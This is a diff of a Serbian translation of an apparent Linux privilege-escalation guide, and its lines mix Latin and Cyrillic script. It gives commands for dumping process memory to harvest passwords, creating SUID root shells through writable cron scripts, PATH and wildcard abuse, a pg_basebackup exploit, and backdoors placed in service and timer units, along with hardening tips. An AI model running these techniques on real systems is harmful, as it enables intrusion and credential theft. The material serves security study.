+`/dev/mem` омогућава приступ **физичкој** меморији система, а не виртуелној меморији. Виртуалном адресном простору језгра може се приступити помоћу /dev/kmem.\
+Обично, `/dev/mem` могу да читају само **root** и чланови групе **kmem** .
 
 ```
 strings /dev/mem -n10 | grep -i PASS
 ```
 
-### ProcDump za Linux
+### <span class="translation-source-anchor" id="procdump-for-linux"></span>ProcDump за Linux
 
-ProcDump je Linux verzija klasičnog alata ProcDump iz paketa Sysinternals za Windows. Preuzmite ga sa [https://github.com/Sysinternals/ProcDump-for-Linux](https://github.com/Sysinternals/ProcDump-for-Linux)
+ProcDump је поново осмишљена верзија класичног алата ProcDump из скупа алата Sysinternals за Windows, прилагођена Linux-у. Преузмите га са [https://github.com/Sysinternals/ProcDump-for-Linux](https://github.com/Sysinternals/ProcDump-for-Linux)
 
 ```
 procdump -p 1714
@@ -418,26 +418,26 @@ Press Ctrl-C to end monitoring without terminating the process.
 [20:21:00 - INFO]: Core dump 0 generated: ./sleep_time_2021-11-03_20:20:58.1714
 ```
 
-### Alatke
+### <span class="translation-source-anchor" id="tools"></span>Alati
 
-Za izbacivanje memorije procesa možete koristiti:
+За испис меморије процеса можете да користите:
 
 - [**https://github.com/Sysinternals/ProcDump-for-Linux**](https://github.com/Sysinternals/ProcDump-for-Linux)
-- [**https://github.com/hajzer/bash-memory-dump**](https://github.com/hajzer/bash-memory-dump) (root) - \_Možete ručno ukloniti zahtev za root privilegijama i izbaciti proces čiji ste vlasnik
-- Skripta A.5 sa [**https://www.delaat.net/rp/2016-2017/p97/report.pdf**](https://www.delaat.net/rp/2016-2017/p97/report.pdf) (potreban je root)
+- [**https://github.com/hajzer/bash-memory-dump**](https://github.com/hajzer/bash-memory-dump) (root) - \_Захтев за root привилегијама можете ручно уклонити и исписати меморију процеса који је у вашем власништву
+- Скрипта A.5 из [**https://www.delaat.net/rp/2016-2017/p97/report.pdf**](https://www.delaat.net/rp/2016-2017/p97/report.pdf) (потребне су root привилегије)
 
-### Kredencijali iz memorije procesa
+### <span class="translation-source-anchor" id="credentials-from-process-memory"></span>Акредитиви из меморије процеса
 
-#### Ručni primer
+#### <span class="translation-source-anchor" id="manual-example"></span>Ручни пример
 
-Ako utvrdite da je authenticator process pokrenut:
+Ако утврдите да је процес аутентификатора покренут:
 
 ```bash
 ps -ef | grep "authenticator"
 root      2027  2025  0 11:46 ?        00:00:00 authenticator
 ```
 
-Možete da izbacite sadržaj procesa (pogledajte prethodne odeljke za različite načine izbacivanja memorije procesa) i da potražite akreditive u memoriji:
+Можете да испишете меморију процеса (погледајте претходне одељке да бисте сазнали различите начине за испис меморије процеса) и потражите акредитиве у меморији:
 
 ```bash
 ./dump-memory.sh 2027
@@ -446,18 +446,18 @@ strings *.dump | grep -i password
 
 #### mimipenguin
 
-Alat [**https://github.com/huntergregal/mimipenguin**](https://github.com/huntergregal/mimipenguin) će **ukrasti akreditive u čistom tekstu iz memorije** i iz nekih **poznatih datoteka**. Za pravilan rad potrebne su mu root privilegije.
+Алат [**https://github.com/huntergregal/mimipenguin**](https://github.com/huntergregal/mimipenguin) ће **украсти акредитиве у отвореном тексту из меморије** и из неких **познатих датотека**. За исправан рад су му потребне root привилегије.
 
-| Funkcija                                          | Naziv procesa       |
+| Функција                                           | Назив процеса         |
 | ------------------------------------------------- | -------------------- |
-| GDM lozinka (Kali Desktop, Debian Desktop)         | gdm-password         |
-| Gnome Keyring (Ubuntu Desktop, ArchLinux Desktop) | gnome-keyring-daemon |
-| LightDM (Ubuntu Desktop)                          | lightdm              |
-| VSFTPd (aktivne FTP veze)                         | vsftpd               |
-| Apache2 (aktivne HTTP Basic Auth sesije)          | apache2              |
-| OpenSSH (aktivne SSH sesije — korišćenje sudo-a)  | sshd:                |
+| Лозинка за GDM (Kali Desktop, Debian Desktop)       | gdm-password         |
+| Гномов привезак за кључеве (Убунту радна површина, Арч Линукс радна површина) | gnome-keyring-daemon |
+| LightDM (Ubuntu за десктоп рачунаре)                          | lightdm              |
+| VSFTPd (активне FTP везе)                   | vsftpd               |
+| Apache2 (aktivne HTTP Basic Auth sesije)         | apache2              |
+| OpenSSH (aktivne SSH sesije – upotreba sudo-a)        | sshd:                |
 
-#### Regex pretrage/[truffleproc](https://github.com/controlplaneio/truffleproc)
+#### <span class="translation-source-anchor" id="search-regexestruffleproc"></span>Regex izrazi za pretragu/[truffleproc](https://github.com/controlplaneio/truffleproc)
 
 ```bash
 # un truffleproc.sh against your current Bash shell (e.g. $$)
@@ -473,40 +473,40 @@ Reading symbols from /lib/x86_64-linux-gnu/librt.so.1...
 # results in /tmp/tmp.o6HV0Pl3fe/results.txt
 ```
 
-## Zakazani/Cron poslovi
+## <span class="translation-source-anchor" id="scheduledcron-jobs"></span>Zakazani/cron poslovi
 
-### Crontab UI (alseambusher) radi kao root – privesc preko web-baziranog scheduler-a
+### <span class="translation-source-anchor" id="crontab-ui-alseambusher-running-as-root--web-based-scheduler-privesc"></span>Crontab UI (alseambusher) pokrenut kao root – eskalacija privilegija putem veb-zakazivača
 
-Ako web „Crontab UI“ panel (alseambusher/crontab-ui) radi kao root i vezan je samo za loopback, i dalje mu možete pristupiti preko SSH prosleđivanja lokalnog porta i napraviti privilegovani posao radi eskalacije.<sup>[[1]](#references)[[4]](#references)</sup>
+Ako veb-panel „Crontab UI” (alseambusher/crontab-ui) radi kao root i vezan je samo za loopback interfejs, i dalje mu možete pristupiti prosleđivanjem lokalnog porta preko SSH-a i napraviti privilegovani posao za eskalaciju.<sup>[[1]](#references)[[4]](#references)</sup>
 
 Uobičajeni niz koraka
-- Otkrijte port dostupan samo preko loopback-a (npr. 127.0.0.1:8000) i Basic-Auth realm pomoću `ss -ntlp` / `curl -v localhost:8000`
+- Otkrijte port dostupan samo preko loopback interfejsa (npr. 127.0.0.1:8000) i Basic-Auth oblast putem `ss -ntlp` / `curl -v localhost:8000`
 - Pronađite akreditive u operativnim artefaktima:
   - Rezervne kopije/skripte sa `zip -P <password>`
-  - systemd jedinica koja otkriva `Environment="BASIC_AUTH_USER=..."`, `Environment="BASIC_AUTH_PWD=..."`
-- Napravite tunel i prijavite se:
+  - systemd jedinica koja izlaže `Environment="BASIC_AUTH_USER=..."`, `Environment="BASIC_AUTH_PWD=..."`
+- Uspostavite tunel i prijavite se:
 ```bash
 ssh -L 9001:localhost:8000 user@target
 # browse http://localhost:9001 and authenticate
 ```
-- Kreirajte zadatak sa visokim privilegijama i odmah ga pokrenite (kreira SUID shell):
+- Napravite posao sa visokim privilegijama i odmah ga pokrenite (napravi SUID ljusku):
 ```bash
 # Name: escalate
 # Command:
 cp /bin/bash /tmp/rootshell && chmod 6777 /tmp/rootshell
 ```
-- Koristite ga:
+- Користите је:
 ```bash
 /tmp/rootshell -p   # root shell
 ```
 
 Ojačavanje bezbednosti
-- Nemoj pokretati Crontab UI kao root; ograniči ga namenskim korisnikom i minimalnim dozvolama
-- Veži ga za localhost i dodatno ograniči pristup firewall-om/VPN-om; nemoj ponovo koristiti lozinke
-- Izbegavaj ugrađivanje tajni u unit datoteke; koristi skladišta tajni ili EnvironmentFile dostupan samo root-u
-- Omogući audit/logovanje izvršavanja poslova na zahtev
+- Nemojte pokretati Crontab UI kao root; ograničite ga namenskim korisnikom i minimalnim dozvolama
+- Vežite ga za localhost i dodatno ograničite pristup pomoću zaštitnog zida/VPN-a; nemojte ponovo koristiti lozinke
+- Izbegavajte ugrađivanje tajni u datoteke jedinica; koristite skladišta tajni ili EnvironmentFile dostupnu samo root-u
+- Omogućite reviziju/evidentiranje pokretanja poslova na zahtev
 
-Proveri da li je neki zakazani posao ranjiv. Možda možeš da iskoristiš skriptu koju izvršava root (wildcard ranjivost? Možeš li da izmeniš datoteke koje koristi root? Da upotrebiš simboličke linkove? Da napraviš određene datoteke u direktorijumu koji koristi root?).
+Proverite da li je neki zakazani posao ranjiv. Možda možete iskoristiti skriptu koju izvršava root (ranjivost sa džoker znakom? možete li da izmenite datoteke koje koristi root? da koristite simboličke veze? da napravite određene datoteke u direktorijumu koji koristi root?).
 
 ```bash
 crontab -l
@@ -514,23 +514,23 @@ ls -al /etc/cron* /etc/at*
 cat /etc/cron* /etc/at* /etc/anacrontab /var/spool/cron/crontabs/root 2>/dev/null | grep -v "^#"
 ```
 
-Ako se koristi `run-parts`, proverite koja će se imena zaista izvršiti:
+Ako se koristi `run-parts`, proverite koji nazivi će se zaista izvršavati:
 
 ```bash
 run-parts --test /etc/cron.hourly
 run-parts --test /etc/cron.daily
 ```
 
-Ovim se izbegavaju lažno pozitivni rezultati. Direktorijum sa periodičnim zadacima u koji može da se upisuje koristan je samo ako se naziv datoteke vašeg payload-a podudara sa lokalnim pravilima za `run-parts`.
+Time se izbegavaju lažno pozitivni rezultati. Direktorijum za periodične zadatke sa dozvolom za upis koristan je samo ako se naziv vaše datoteke sa korisnim sadržajem podudara sa lokalnim pravilima za `run-parts`.
 
-### Cron putanja
+### <span class="translation-source-anchor" id="cron-path"></span>Cron putanja
 
-Na primer, u _/etc/crontab_ možete pronaći PATH: _PATH=**/home/user**:/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin_
+Na primer, u datoteci _/etc/crontab_ možete pronaći PATH: _PATH=**/home/user**:/usr/local/sbin:/usr/local/bin:/sbin:/bin:/usr/sbin:/usr/bin_
 
-(_Imajte na umu da korisnik „user“ ima dozvole za pisanje u direktorijum /home/user_)
+(_Imajte na umu da korisnik „user“ ima dozvolu za pisanje u /home/user_)
 
-Ako root korisnik u ovom crontab-u pokuša da izvrši neku komandu ili skriptu bez zadavanja putanje, na primer: _\* \* \* \* root overwrite.sh_\
-onda možete dobiti root shell pomoću:
+Ako u ovoj crontab datoteci korisnik root pokuša da izvrši neku komandu ili skriptu bez podešavanja putanje. Na primer: _\* \* \* \* root overwrite.sh_\
+Zatim možete dobiti root ljusku pomoću:
 
 ```bash
 echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/overwrite.sh
@@ -538,17 +538,17 @@ echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > /home/user/overwrite.sh
 /tmp/bash -p #The effective uid and gid to be set to the real uid and gid
 ```
 
-### Cron koji koristi skriptu sa džoker znakom (Wildcard Injection)
+### <span class="translation-source-anchor" id="cron-using-a-script-with-a-wildcard-wildcard-injection"></span>Cron koji koristi skriptu sa džoker znakom (ubacivanje džoker znaka)
 
-Ako se skripta izvršava kao root i unutar komande sadrži „**\***“, možete to da iskoristite da izazovete neočekivane stvari (kao što je privesc). Primer:
+Ako skripta koju izvršava root sadrži „**\***“ unutar komande, možete to iskoristiti da izazovete neočekivane stvari (kao što je eskalacija privilegija). Primer:
 
 ```bash
 rsync -a *.sh rsync://host.back/src/rbd #You can create a file called "-e sh myscript.sh" so the script will execute our script
 ```
 
-**Ako ispred wildcard-a stoji putanja kao što je** _**/some/path/\***_ **, nije ranjiv (čak ni** _**./\***_ **nije).**
+**Ako ispred džoker znaka stoji putanja kao što je** _**/some/path/\***_ **, nije ranjivo (čak ni** _**./\***_ **nije).**
 
-Pročitajte sledeću stranicu za još trikova za iskorišćavanje wildcard-a:
+Na sledećoj stranici pročitajte više trikova za iskorišćavanje džoker znakova:
 
 
 {{#ref}}
@@ -556,13 +556,13 @@ Pročitajte sledeću stranicu za još trikova za iskorišćavanje wildcard-a:
 {{#endref}}
 
 
-### Injekcija u Bash aritmetičkom proširenju u cron parserima logova
+### <span class="translation-source-anchor" id="bash-arithmetic-expansion-injection-in-cron-log-parsers"></span>Ubacivanje u Bash aritmetičku ekspanziju u cron parserima zapisa dnevnika
 
-Bash aritmetika može da protumači nepouzdan tekst kao izraz. U određenim Bash kontekstima, indeks niza unutar tog izraza može da izvrši zamenu komandom. Ako privilegovani cron/parser ubaci tekst iz loga kojim upravlja napadač u takvo aritmetičko poređenje, zamena može da se izvrši uz privilegije parsera.<sup>[[22]](#references)</sup> Ovo zavisi od tačnog Bash izraza i verzije; samostalni niz `$(...)0` u proširenoj promenljivoj nije pouzdan dokaz da će se izraz ponovo obraditi.
+Bash aritmetički izraz može da protumači nepouzdan tekst kao izraz. U pogođenim Bash kontekstima, indeks niza unutar tog izraza može da izvrši zamenu komande. Ako privilegovani cron/parser unese tekst zapisa dnevnika pod kontrolom napadača u takvo aritmetičko poređenje, zamena može da se izvrši sa identitetom parsera.<sup>[[22]](#references)</sup> To zavisi od konkretnog Bash izraza i verzije; samostalni niz `$(...)0` u proširenoj promenljivoj sam po sebi nije pouzdan dokaz ponovnog tumačenja.
 
-Ulaz može poticati i iz metapodataka datoteke ili drugog polja pročitanog sa lokacije u koju korisnik može da upisuje. Na primer, privilegovana skripta za čišćenje koja čita oznaku `Producer` sa slike i poredi je pomoću `[[ "$producer" -eq "expected" ]]` vrši aritmetičko poređenje, iako je promenljiva stavljena pod navodnike. Utvrdite koji identitet se koristi za zakazani zadatak, koje datoteke mogu da obezbede oznaku, koje se transformacije obavljaju pre poređenja i kako se tačno ponaša Bash. Za tekstualne oznake koristite poređenje nizova; za brojeve proverite da li se ulaz sastoji samo od decimalnih cifara pre aritmetičke obrade. Pogledajte [Bash arithmetic rules](https://www.gnu.org/software/bash/manual/html_node/Shell-Arithmetic.html).
+Ulaz može da potiče i iz metapodataka datoteke ili drugog polja pročitanog sa lokacije u koju korisnik može da upisuje. Na primer, privilegovana skripta za čišćenje koja čita oznaku `Producer` sa slike i poredi je pomoću `[[ "$producer" -eq "expected" ]]` vrši aritmetičko poređenje, iako je promenljiva pod navodnicima. Pratite zakazani identitet, datoteke iz kojih može da potiče oznaka, sve transformacije pre poređenja i tačno Bash ponašanje. Za tekstualne oznake koristite poređenje nizova; za brojeve proverite da se ulaz sastoji od decimalnih cifara pre aritmetičke obrade. Pogledajte [pravila Bash aritmetike](https://www.gnu.org/software/bash/manual/html_node/Shell-Arithmetic.html).
 
-- Uobičajen ranjiv obrazac:
+- Tipičan ranjivi obrazac:
   ```bash
   #!/bin/bash
   # Example: parse a log and "sum" a count field coming from the log
@@ -572,18 +572,18 @@ Ulaz može poticati i iz metapodataka datoteke ili drugog polja pročitanog sa l
   done < /var/www/app/log/application.log
   ```
 
-- Безбедна локална провера понашања механизма индексирања низа (без привилегованог процеса или измене датотеке):
+- Bezbedna provera lokalnog ponašanja mehanizma indeksa niza (bez privilegovanog procesa ili izmene datoteke):
   ```bash
   code='x[$(printf marker >&2)]'
   [[ 200 -eq "$code" ]]
   # Bash may print "marker" while evaluating the arithmetic operand.
   ```
 
-Pratite stvarnu zakazanu skriptu i doslovnu putanju ulaza koju otvara. Čak i kada log datoteka sama nije upisiva, korisnik koji može da piše u njen nadređeni direktorijum koji nije sticky i da mu pristupi može da zameni njen unos u direktorijumu; `namei -l` pomaže da se razlikuju te dozvole. Druga upisiva putanja loga, nečitljiv scheduler ili parser koji nikada ne evaluira to polje kao Bash aritmetiku ne potvrđuju ovu putanju.
+Pratite stvarnu zakazanu skriptu i doslovnu putanju ulazne datoteke koju otvara. Čak i kada u samu datoteku dnevnika nije moguće upisivati, korisnik koji može da upisuje u njen roditeljski direktorijum koji nema sticky bit i da pristupi tom direktorijumu možda može da zameni njen unos u direktorijumu; `namei -l` pomaže da se razlikuju te dozvole. Druga putanja dnevnika u koju je moguće upisivati, nedostupan raspoređivač ili parser koji nikada ne tumači to polje kao Bash aritmetiku ne potvrđuju ovu mogućnost.
 
-### Prepisivanje cron skripte i symlink
+### <span class="translation-source-anchor" id="cron-script-overwriting-and-symlink"></span>Prepisivanje cron skripte i simbolička veza
 
-Ako **možete da izmenite cron skriptu** koju izvršava root, veoma lako možete da dobijete shell:
+Ako **možete da izmenite cron skriptu** koju izvršava root, veoma lako možete dobiti shell:
 
 ```bash
 echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > </PATH/CRON/SCRIPT>
@@ -591,57 +591,57 @@ echo 'cp /bin/bash /tmp/bash; chmod +s /tmp/bash' > </PATH/CRON/SCRIPT>
 /tmp/bash -p
 ```
 
-Ako skripta koju izvršava root koristi **direktorijum kojem imate pun pristup**, možda bi bilo korisno da obrišete taj direktorijum i **napravite symlink direktorijum ka drugom direktorijumu** koji sadrži skriptu pod vašom kontrolom.
+Ako skripta koju izvršava root koristi **direktorijum kojem imate pun pristup**, možda bi bilo korisno da obrišete taj direktorijum i **napravite simboličku vezu ka drugom direktorijumu** u kojem se nalazi skripta pod vašom kontrolom
 
 ```bash
 ln -d -s </PATH/TO/POINT> </PATH/CREATE/FOLDER>
 ```
 
-### Provera symlinkova i bezbednije rukovanje datotekama
+### <span class="translation-source-anchor" id="symlink-validation-and-safer-file-handling"></span>Provera simboličkih veza i bezbedniji rad sa datotekama
 
-Prilikom pregleda privilegovanih skripti/binarnih datoteka koje čitaju ili upisuju datoteke prema putanji, proverite kako se obrađuju linkovi:
+Pri proveri privilegovanih skripti i binarnih datoteka koje čitaju ili upisuju datoteke po putanji, proverite kako se obrađuju veze:
 
-- `stat()` prati symlink i vraća metapodatke cilja.
-- `lstat()` vraća metapodatke samog linka.
-- `readlink -f` i `namei -l` pomažu da se razreši konačni cilj i prikažu dozvole za svaku komponentu putanje.
+- `stat()` prati simboličku vezu i vraća metapodatke cilja.
+- `lstat()` vraća metapodatke same veze.
+- `readlink -f` i `namei -l` pomažu da se utvrdi krajnji cilj i prikažu dozvole svake komponente putanje.
 
 ```bash
 readlink -f /path/to/link
 namei -l /path/to/link
 ```
 
-Za defanzivce/programere, bezbedniji obrasci protiv trikova sa symlinkovima uključuju:
+Bezbedniji obrasci za zaštitu od trikova sa simboličkim vezama uključuju:
 
-- `O_EXCL` sa `O_CREAT`: ne uspeva ako putanja već postoji (blokira linkove/datoteke koje je napadač unapred kreirao).
+- `O_EXCL` uz `O_CREAT`: prijavljuje grešku ako putanja već postoji (sprečava napadača da unapred napravi veze/datoteke).
 - `openat()`: radi u odnosu na pouzdani deskriptor datoteke direktorijuma.
 - `mkstemp()`: atomski kreira privremene datoteke sa bezbednim dozvolama.
 
-### Prilagođeni, potpisani cron binarni fajlovi sa sadržajem koji može da se menja
-Običan korisnik koji može da menja tačan binarni fajl koji pokreće root cron posao može da pređe granicu privilegija, ali provera prilagođenog potpisa može da odbaci nepotpisanu zamenu. U dokumentovanom slučaju, ELF u vlasništvu root-a imao je režim `0760`, što je omogućavalo članu njegove grupe da ga menja, dok je vlasnik root mogao da ga izvršava. Vidljivi trag procesa pokazao je da je `objcopy` izdvajao `.text_sig` pre nego što je posao pokrenuo binarni fajl; cela skripta za proveru nije bila čitljiva.<sup>[[2]](#references)</sup>
+### <span class="translation-source-anchor" id="custom-signed-cron-binaries-with-writable-payloads"></span>Cron binarne datoteke sa prilagođenim potpisom i upisivim sadržajem
+Običan korisnik koji može da upisuje u tačnu binarnu datoteku koju pokreće cron zadatak sa privilegijama root-a može da pređe granicu privilegija, ali provera prilagođenog potpisa može da odbaci nezamenjenu verziju. U dokumentovanom slučaju, ELF datoteka u vlasništvu root-a imala je režim `0760`, što je članu njene grupe omogućavalo da je menja, dok je vlasnik root mogao da je izvršava. Vidljiv trag procesa pokazao je da `objcopy` izdvaja `.text_sig` pre nego što zadatak pokrene binarnu datoteku; cela skripta za proveru nije bila čitljiva.<sup>[[2]](#references)</sup>
 
-Zamena koja je uspela bila je potpisana procurenim privatnim materijalom za potpisivanje pomoću ELF signer-a. Njegova [dokumentacija formata](https://github.com/NUAA-WatchDog/linux-elf-binary-signer) opisuje odeljak potpisa izveden iz `.text` izvršne datoteke. Nije pokazano da samo dodavanje sertifikata ili odgovarajućeg niza u `.text_sig` zadovoljava nevidljivu proveru. Pre nego što zaključite da je binarni fajl koji može da se menja ranjiv na eksploataciju, proverite stvarnu zakazanu putanju, efektivna prava za izmenu, root pokretanje i pravila verifikacije. Odeljak `.text_sig` sam po sebi samo je naznaka za proveru.
+Uspešna zamena potpisana je procurenim privatnim materijalom za potpisivanje pomoću ELF potpisivača. Njegova [dokumentacija o formatu](https://github.com/NUAA-WatchDog/linux-elf-binary-signer) opisuje odeljak potpisa izveden iz izvršne datoteke `.text`. Nije pokazano da samo dodavanje sertifikata ili odgovarajućeg niza u `.text_sig` zadovoljava nevidljivu proveru. Pre nego što zaključite da je binarna datoteka sa potpisom koja može da se menja iskoristiva, proverite stvarnu zakazanu putanju, efektivna prava upisa, root poziv i pravila provere. Odeljak `.text_sig` sam po sebi samo je naznaka za proveru.
 
-### Česti cron poslovi
+### <span class="translation-source-anchor" id="frequent-cron-jobs"></span>Često pokretani cron zadaci
 
-Možete pratiti procese da biste pronašli procese koji se izvršavaju na svakih 1, 2 ili 5 minuta. Možda možete to da iskoristite za eskalaciju privilegija.
+Možete da nadgledate procese kako biste pronašli one koji se izvršavaju svakih 1, 2 ili 5 minuta. Možda možete to da iskoristite za eskalaciju privilegija.
 
-Na primer, da biste **pratili svakih 0.1s tokom 1 minuta**, **sortirali po najmanje izvršavanim komandama** i obrisali komande koje su najčešće izvršavane, možete da uradite sledeće:
+Na primer, da biste **nadgledali na svakih 0,1 s tokom 1 minuta**, **sortirali po broju izvršavanja komandi u rastućem redosledu** i obrisali komande koje su izvršene najviše puta, možete da uradite sledeće:
 
 ```bash
 for i in $(seq 1 610); do ps -e --format cmd >> /tmp/monprocs.tmp; sleep 0.1; done; sort /tmp/monprocs.tmp | uniq -c | grep -v "\[" | sed '/^.\{200\}./d' | sort | grep -E -v "\s*[6-9][0-9][0-9]|\s*[0-9][0-9][0-9][0-9]"; rm /tmp/monprocs.tmp;
 ```
 
-**Možete koristiti i** [**pspy**](https://github.com/DominicBreuker/pspy/releases) (nadgleda i izlistava svaki pokrenuti proces).
+**Možete da koristite i** [**pspy**](https://github.com/DominicBreuker/pspy/releases) (nadgledaće i izlistati svaki proces koji se pokrene).
 
-### Root rezervne kopije koje čuvaju mode bitove koje je postavio napadač (pg_basebackup)
+### <span class="translation-source-anchor" id="root-backups-that-preserve-attacker-set-mode-bits-pg_basebackup"></span>Резервне копије са привилегијама root које чувају битове режима које је поставио нападач (pg_basebackup)
 
-Ako cron u vlasništvu root-a pokreće `pg_basebackup` (ili bilo koju rekurzivnu kopiju) nad direktorijumom baze podataka u koji možete da pišete, možete postaviti **SUID/SGID binary** koji će biti ponovo kopiran kao **root:root**, sa istim mode bitovima, u izlaznu lokaciju rezervne kopije.<sup>[[26]](#references)</sup>
+Ако cron посао у власништву root-а покреће `pg_basebackup` (или било коју рекурзивну копију) над директоријумом базе података у који можете да уписујете, можете подметнути **SUID/SGID бинарну датотеку** која ће бити поново копирана као **root:root** , са истим битовима режима, у одредиште резервне копије.<sup>[[26]](#references)</sup>
 
-Tipičan tok otkrivanja (kao DB korisnik sa niskim privilegijama):
-- Koristite `pspy` da uočite root cron koji svakog minuta poziva nešto poput `/usr/lib/postgresql/14/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/`.
-- Potvrdite da možete da pišete u izvorni klaster (npr. `/var/lib/postgresql/14/main`) i da odredište (`/opt/backups/current`) postaje u vlasništvu root-a nakon pokretanja zadatka.
+Уобичајени ток откривања (као корисник базе података са ниским привилегијама):
+- Користите `pspy` да уочите cron посао root-а који сваког минута позива нешто попут `/usr/lib/postgresql/14/bin/pg_basebackup -h /var/run/postgresql -U postgres -D /opt/backups/current/`.
+- Проверите да ли можете да уписујете у изворни кластер (нпр. `/var/lib/postgresql/14/main`) и да ли одредиште (`/opt/backups/current`) након покретања посла постаје у власништву root-а.
 
-Eksploatacija:
+Exploit:
 
 ```bash
 # As the DB service user owning the cluster directory
@@ -654,17 +654,17 @@ ls -l /opt/backups/current/bash  # expect -rwsrwsrwx 1 root root ... bash
 /opt/backups/current/bash -p    # root shell without dropping privileges
 ```
 
-Ovo funkcioniše zato što `pg_basebackup` pri kopiranju klastera čuva bitove režima pristupa fajlovima; kada ga pokrene root, odredišni fajlovi nasleđuju **vlasništvo root-a + SUID/SGID koje je izabrao napadač**. Svaka slična privilegovana rutina za pravljenje rezervnih kopija/kopiranje koja čuva dozvole i upisuje u izvršnu lokaciju ranjiva je.
+Ово функционише зато што `pg_basebackup` приликом копирања кластера чува битове режима датотека; када га покрене root, одредишне датотеке наслеђују **власништво root-а + SUID/SGID битове које је изабрао нападач**. Сваки сличан привилеговани поступак прављења резервне копије или копирања који чува дозволе и уписује на локацију са које је могуће извршавање подложан је нападу.
 
-### Nevidljivi cron poslovi
+### <span class="translation-source-anchor" id="invisible-cron-jobs"></span>Невидљиви cron послови
 
-Moguće je napraviti cronjob tako što se **posle komentara doda znak za povratak na početak reda** (bez znaka za novi red), a cron posao će raditi. Primer (obratite pažnju na znak za povratak na početak reda):
+Могуће је направити cron посао тако што се **после коментара дода знак за повратак на почетак реда** (без знака за нови ред), а cron посао ће радити. Пример (обратите пажњу на знак за повратак на почетак реда):
 
 ```bash
 #This is a comment inside a cron config file\r* * * * * echo "Surprise!"
 ```
 
-Da biste otkrili ovu vrstu prikrivenog unosa, pregledajte cron fajlove alatima koji prikazuju kontrolne znakove:
+Да бисте открили овакве скривене уносе, прегледајте cron датотеке алатима који приказују контролне знакове:
 
 ```bash
 cat -A /etc/crontab
@@ -673,26 +673,26 @@ sed -n 'l' /etc/crontab /etc/cron.d/* 2>/dev/null
 xxd /etc/crontab | head
 ```
 
-## Servisi
+## <span class="translation-source-anchor" id="services"></span>Servisi
 
-### _.service_ datoteke u koje može da se piše
+### <span class="translation-source-anchor" id="writable-service-files"></span>Датотеке _.service_ у које се може уписивати
 
-Proverite da li možete da pišete u neku `.service` datoteku. Ako možete, **mogli biste da je izmenite** tako da **pokreće** vaš **backdoor kada se** servis **pokrene**, **ponovo pokrene** ili **zaustavi** (možda ćete morati da sačekate da se mašina ponovo pokrene).\
-Na primer, napravite svoj backdoor unutar .service datoteke pomoću **`ExecStart=/tmp/script.sh`**
+Проверите да ли можете да уписујете у неку датотеку `.service`. Ако можете, **можете да је измените** тако да **извршава** ваша **задња врата када се услуга** **покрене**, **поново покрене** или **заустави** (можда ћете морати да сачекате да се машина поново покрене).\
+На пример, направите задња врата унутар датотеке .service помоћу **`ExecStart=/tmp/script.sh`**
 
-### Binarne datoteke servisa u koje može da se piše
+### <span class="translation-source-anchor" id="writable-service-binaries"></span>Бинарне датотеке услуга у које се може уписивати
 
-Imajte na umu da ako imate **dozvole za pisanje nad binarnim datotekama koje pokreću servisi**, možete da ih zamenite backdoor-ima, tako da će se backdoor-i pokrenuti kada se servisi ponovo pokrenu.
+Имајте на уму да, ако имате **дозволу за упис у бинарне датотеке које извршавају услуге**, можете да их замените задњим вратима, па ће се она извршити када се услуге поново покрену.
 
-### systemd PATH - Relativne putanje
+### <span class="translation-source-anchor" id="systemd-path---relative-paths"></span>systemd PATH — релативне путање
 
-Možete da vidite PATH koji koristi **systemd** pomoću:
+PATH који користи **systemd** можете да видите помоћу:
 
 ```bash
 systemctl show-environment
 ```
 
-Ako utvrdite da možete da **pišete** u bilo kom direktorijumu putanje, možda ćete moći da **eskalirate privilegije**. Potrebno je da potražite **relativne putanje koje se koriste u konfiguracionim datotekama servisa**, kao što su:
+Ако утврдите да можете да **уписујете** у неки од директоријума у путањи, можда ћете моћи да **повисите привилегије**. Потражите **релативне путање које се користе у конфигурационим датотекама услуга** , као што су:
 
 ```bash
 ExecStart=faraday-server
@@ -700,23 +700,23 @@ ExecStart=/bin/sh -ec 'ifup --allow=hotplug %I; ifquery --state %I'
 ExecStop=/bin/sh "uptux-vuln-bin3 -stuff -hello"
 ```
 
-Zatim napravite **izvršnu datoteku** sa **istim imenom kao binarna datoteka sa relativnom putanjom** unutar systemd PATH direktorijuma u koji možete da pišete. Kada se od servisa zatraži da izvrši ranjivu radnju (**Start**, **Stop**, **Reload**), izvršiće se vaš **backdoor** (neprivilegovani korisnici obično ne mogu da pokreću/zaustavljaju servise, ali proverite da li možete da koristite `sudo -l`).
+Затим направите **извршну датотеку** са **истим именом као бинарна датотека из релативне путање** у директоријуму systemd PATH у који можете да уписујете. Када се од услуге затражи да изврши рањиву радњу (**покретање**, **заустављање**, **поновно учитавање**), извршиће се ваша **задња врата** (корисници без привилегија обично не могу да покрећу и заустављају услуге, али проверите да ли можете да користите `sudo -l`).
 
-**Saznajte više o servisima pomoću `man systemd.service`.**
+**Сазнајте више о услугама помоћу `man systemd.service`.**
 
-## **Timers**
+## <span class="translation-source-anchor" id="timers"></span>**Тајмери**
 
-**Timers** su systemd unit datoteke čiji se naziv završava sa `**.timer**` i koje upravljaju datotekama `**.service**` ili događajima. **Timers** se mogu koristiti kao alternativa za cron jer imaju ugrađenu podršku za kalendarske vremenske događaje i monotone vremenske događaje i mogu se izvršavati asinhrono.
+**Тајмери** су датотеке јединица systemd-а чији се назив завршава са `**.timer**` и које управљају датотекама `**.service**` или догађајима. **Тајмери** се могу користити као алтернатива cron-у, јер имају уграђену подршку за календарске и монотоне временске догађаје и могу да се извршавају асинхроно.
 
-Možete izlistati sve timers pomoću:
+Sve tajmere možete izlistati pomoću:
 
 ```bash
 systemctl list-timers --all
 ```
 
-### Tajmeri sa dozvolom za upis
+### <span class="translation-source-anchor" id="writable-timers"></span>Tajmeri sa dozvolom za upis
 
-Ako možete da izmenite tajmer, možete da ga naterate da izvršava postojeće jedinice systemd.unit (kao što su `.service` ili `.target`).
+Ako možete da izmenite tajmer, možete podesiti da izvršava neki od postojećih objekata systemd.unit (kao što su `.service` ili `.target`)
 
 ```bash
 Unit=backdoor.service
@@ -724,16 +724,16 @@ Unit=backdoor.service
 
 U dokumentaciji možete pročitati šta je jedinica:
 
